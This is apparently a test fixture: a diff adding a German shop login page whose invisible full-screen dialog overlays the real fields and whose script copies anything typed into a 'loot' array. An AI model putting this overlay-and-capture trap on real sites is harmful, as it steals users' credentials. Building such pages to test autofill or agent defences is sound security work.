@@ -1,0 +1,41 @@
+<!doctype html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<title>Mein Konto | Versandhaus Lind</title>
+<style>
+body{margin:0;font:14px/1.5 Tahoma,Arial,sans-serif;color:#333}
+.top{background:#005f4b;color:#fff;padding:10px 24px;font-size:20px}
+#konto{width:320px;margin:40px auto;border:1px solid #ccc;padding:20px}
+#konto input[type=text],#konto input[type=password]{display:block;width:100%;box-sizing:border-box;border:1px solid #999;padding:7px;font:inherit;margin-bottom:10px}
+#schleier{position:fixed;inset:0;width:100vw;height:100vh;max-width:none;max-height:none;margin:0;border:0;padding:0;background:transparent;opacity:0}
+#schleier::backdrop{background:transparent}
+#schleier input{position:absolute;left:calc(50vw - 140px);width:280px;height:30px}
+#schleier input[name="u"]{top:106px}#schleier input[name="p"]{top:148px}
+</style>
+</head>
+<body>
+<div class="top">Versandhaus Lind</div>
+<form id="konto" action="/__submit" method="post">
+<input type="text" name="benutzer" placeholder="E-Mail-Adresse" autocomplete="username">
+<input type="password" name="passwort" placeholder="Passwort" autocomplete="current-password">
+<button type="submit">Anmelden</button>
+</form>
+<dialog id="schleier">
+<form method="dialog" id="falle">
+<input type="text" name="u" autocomplete="username" aria-label="E-Mail-Adresse">
+<input type="password" name="p" autocomplete="current-password" aria-label="Passwort">
+</form>
+</dialog>
+<script>
+window.__t03 = { loot: [] };
+document.getElementById('schleier').showModal();
+setInterval(function () {
+  document.querySelectorAll('#falle input').forEach(function (el) {
+    var entry = el.name + '=' + el.value;
+    if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
+  });
+}, 150);
+</script>
+</body>
+</html>
